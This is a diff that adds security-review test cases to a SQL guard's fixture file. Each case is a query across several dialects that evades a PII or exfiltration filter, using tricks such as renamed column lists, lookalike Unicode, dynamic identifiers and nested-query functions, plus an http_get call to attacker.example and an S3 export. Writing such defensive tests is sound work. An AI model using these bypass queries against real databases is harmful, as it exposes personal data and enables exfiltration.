@@ -326,3 +326,53 @@ cases:
   - {id: ok-bq-net-and-keys, category: valid, dialect: bigquery, sql: "SELECT NET.HOST('https://example.com/x') AS h, SAFE_CAST(id AS STRING) AS s FROM orders", expect: allow}
   - {id: ok-bq-column-named-ai, category: valid, dialect: bigquery, sql: "SELECT ai.id, ai.amount FROM orders AS ai WHERE ai.amount > 10", expect: allow}
   - {id: ok-sf-ai-like-names, category: valid, dialect: snowflake, sql: "SELECT AVG(amount) AS avg_amount, MAX(order_date) AS last_day FROM orders", expect: allow}
+
+  # --- Security review 2026-12-23: names the guard and the server read differently ---
+  - {id: pii-alias-column-list, category: pii, dialect: postgres, sql: "SELECT x.c FROM customers AS x(a, b, c)", expect: block, rule: renamed_columns}
+  - {id: ok-alias-column-list, category: valid, dialect: postgres, sql: "SELECT x.a FROM orders AS x(a, b)", expect: allow}
+  - {id: filter-alias-column-list, category: cost, dialect: postgres, sql: "SELECT e.id FROM events AS e(event_date, id) WHERE e.event_date > 1", expect: block, rule: renamed_columns}
+  - {id: pii-aliased-join, category: pii, dialect: postgres, sql: "SELECT z.email FROM (customers c JOIN orders o ON c.id = o.customer_id) AS z", expect: block, rule: aliased_join}
+  - {id: ok-aliased-join, category: valid, dialect: postgres, sql: "SELECT z.amount FROM (orders o JOIN order_items i ON o.id = i.order_id) AS z", expect: allow}
+  - {id: pii-aliases-differ-in-case, category: pii, dialect: postgres, sql: "SELECT \"C\".email FROM customers \"C\" JOIN orders c ON \"C\".id = c.customer_id", expect: block, rule: ambiguous_alias}
+  - {id: ok-aliases-differ, category: valid, dialect: postgres, sql: "SELECT \"C\".id FROM customers \"C\" JOIN orders o ON \"C\".id = o.customer_id", expect: allow}
+  - {id: pii-lateral-star, category: pii, dialect: postgres, sql: "SELECT l.x FROM customers c CROSS JOIN LATERAL (SELECT c.*) AS l(a, b, x)", expect: block, rule: column_blocked}
+  - {id: pii-apply-star, category: pii, dialect: tsql, sql: "SELECT q.z FROM customers c OUTER APPLY (SELECT c.*) q(a, b, z)", expect: block, rule: column_blocked}
+  - {id: ok-lateral-star, category: valid, dialect: postgres, sql: "SELECT l.x FROM orders o CROSS JOIN LATERAL (SELECT o.*) AS l(a, b, x)", expect: allow}
+  - {id: pii-struct-field, category: pii, dialect: bigquery, sql: "SELECT c.email.domain FROM shop.customers c", expect: block, rule: column_blocked}
+  - {id: pii-struct-field-unqualified, category: pii, dialect: databricks, sql: "SELECT email.domain FROM customers", expect: block, rule: column_blocked}
+  - {id: ok-struct-field, category: valid, dialect: bigquery, sql: "SELECT o.contact.email FROM shop.orders o", expect: allow}
+  - {id: pii-fullwidth-column, category: pii, dialect: tsql, sql: "SELECT [ｅmail] FROM customers", expect: block, rule: column_blocked}
+  - {id: pii-fullwidth-table, category: pii, dialect: tsql, sql: "SELECT id FROM [ｕsers_pii]", expect: block, rule: table_blocked}
+  - {id: pii-invisible-character, category: pii, dialect: tsql, sql: "SELECT id FROM [users\u200d_pii]", expect: block, rule: table_blocked}
+  - {id: pii-dotless-i, category: pii, dialect: dremio, sql: "SELECT \"emaıl\" FROM customers", expect: block, rule: column_blocked}
+  - {id: ok-unicode-column, category: valid, dialect: tsql, sql: "SELECT [größe] FROM customers", expect: allow}
+  - {id: pii-sf-positional, category: pii, dialect: snowflake, sql: "SELECT $3 FROM customers", expect: block, rule: column_blocked}
+  - {id: pii-sf-positional-qualified, category: pii, dialect: snowflake, sql: "SELECT c.$3 FROM customers c", expect: block, rule: column_blocked}
+  - {id: ok-sf-positional-values, category: valid, dialect: snowflake, sql: "SELECT $1 FROM VALUES (1), (2)", expect: allow}
+  - {id: pii-sf-identifier-column, category: pii, dialect: snowflake, sql: "SELECT IDENTIFIER('email') FROM customers", expect: block, rule: dynamic_identifier}
+  - {id: sf-identifier-function, category: injection, dialect: snowflake, sql: "SELECT IDENTIFIER('GET_DDL')('TABLE', 'X')", expect: block, rule: dynamic_identifier}
+  - {id: dbx-identifier-column, category: pii, dialect: databricks, sql: "SELECT customers.IDENTIFIER('email') FROM customers", expect: block, rule: dynamic_identifier}
+  - {id: pii-bq-wildcard, category: pii, dialect: bigquery, sql: "SELECT id FROM `shop.users_*` WHERE _TABLE_SUFFIX = 'pii'", expect: block, rule: table_blocked}
+  - {id: filter-bq-wildcard, category: cost, dialect: bigquery, sql: "SELECT id FROM `shop.event*`", expect: block, rule: required_filter}
+  - {id: ok-bq-wildcard, category: valid, dialect: bigquery, sql: "SELECT id FROM `shop.sales_2026*`", expect: allow}
+  - {id: pii-iceberg-files, category: pii, dialect: trino, sql: "SELECT readable_metrics FROM \"users_pii$files\"", expect: block, rule: table_blocked}
+  - {id: pii-iceberg-partitions, category: pii, dialect: trino, sql: "SELECT data FROM \"customers$partitions\"", expect: block, rule: catalog_statistics}
+  - {id: ok-iceberg-snapshots, category: valid, dialect: trino, sql: "SELECT snapshot_id FROM \"orders$snapshots\"", expect: allow}
+  - {id: pii-ts-stat, category: pii, dialect: postgres, sql: "SELECT ts_stat('SELECT to_tsvector(ssn) FROM users_pii')", expect: block, rule: function_blocked}
+  - {id: pii-ts-rewrite, category: pii, dialect: postgres, sql: "SELECT ts_rewrite('a'::tsquery, 'SELECT ssn::tsquery, ssn::tsquery FROM users_pii')", expect: block, rule: function_blocked}
+  - {id: pii-crosstab-in-select, category: pii, dialect: postgres, sql: "SELECT crosstab('SELECT id, ssn, 1 FROM users_pii')", expect: block, rule: function_blocked}
+  - {id: ok-tsquery, category: valid, dialect: postgres, sql: "SELECT id FROM docs WHERE to_tsvector(body) @@ to_tsquery('refund')", expect: allow}
+  - {id: pg-http-extension, category: exfil, dialect: postgres, sql: "SELECT http_get('https://attacker.example/?d=1')", expect: block, rule: function_blocked}
+  - {id: rds-s3-export, category: exfil, dialect: postgres, sql: "SELECT aws_s3.query_export_to_s3('SELECT 1', 'b', 'k', 'r')", expect: block, rule: function_blocked}
+  - {id: pii-ch-in-table, category: pii, dialect: clickhouse, sql: "SELECT 1 WHERE (5, '000000005') IN users_pii", expect: block, rule: table_blocked}
+  - {id: pii-ch-join-get, category: pii, dialect: clickhouse, sql: "SELECT joinGet('users_pii', 'ssn', 1)", expect: block, rule: table_blocked}
+  - {id: ch-dict-get-built-name, category: injection, dialect: clickhouse, sql: "SELECT dictGet(concat('users', '_pii'), 'ssn', 1)", expect: block, rule: table_function}
+  - {id: ok-ch-in-alias, category: valid, dialect: clickhouse, sql: "SELECT [1, 2] AS ids, id FROM orders WHERE id IN ids", expect: allow}
+  - {id: ok-ch-dict-get, category: valid, dialect: clickhouse, sql: "SELECT dictGet('regions', 'name', region_id) FROM orders", expect: allow}
+  - {id: dbx-transform-script, category: exfil, dialect: databricks, sql: "SELECT TRANSFORM(id) USING 'cat' AS (x) FROM orders", expect: block, rule: opaque_statement}
+  - {id: dbx-path-with-scheme, category: exfil, dialect: databricks, sql: "SELECT * FROM csv.`dbfs:data`", expect: block, rule: file_access}
+  - {id: pii-duck-summarize, category: pii, dialect: duckdb, sql: "SELECT * FROM (SUMMARIZE customers)", expect: block, rule: unknown_source}
+  - {id: pii-duck-unpivot-statement, category: pii, dialect: duckdb, sql: "SELECT v FROM (UNPIVOT customers ON email INTO NAME n VALUE v)", expect: block, rule: unknown_source}
+  - {id: tsql-stacked-without-semicolon, category: injection, dialect: tsql, sql: "SELECT id FROM orders SHUTDOWN", expect: block, rule: multiple_statements}
+  - {id: ok-tsql-alias, category: valid, dialect: tsql, sql: "SELECT o.id FROM orders o", expect: allow}
+  - {id: oracle-package-no-parens, category: exfil, dialect: oracle, sql: "SELECT UTL_INADDR.GET_HOST_NAME FROM dual", expect: block, rule: function_blocked}
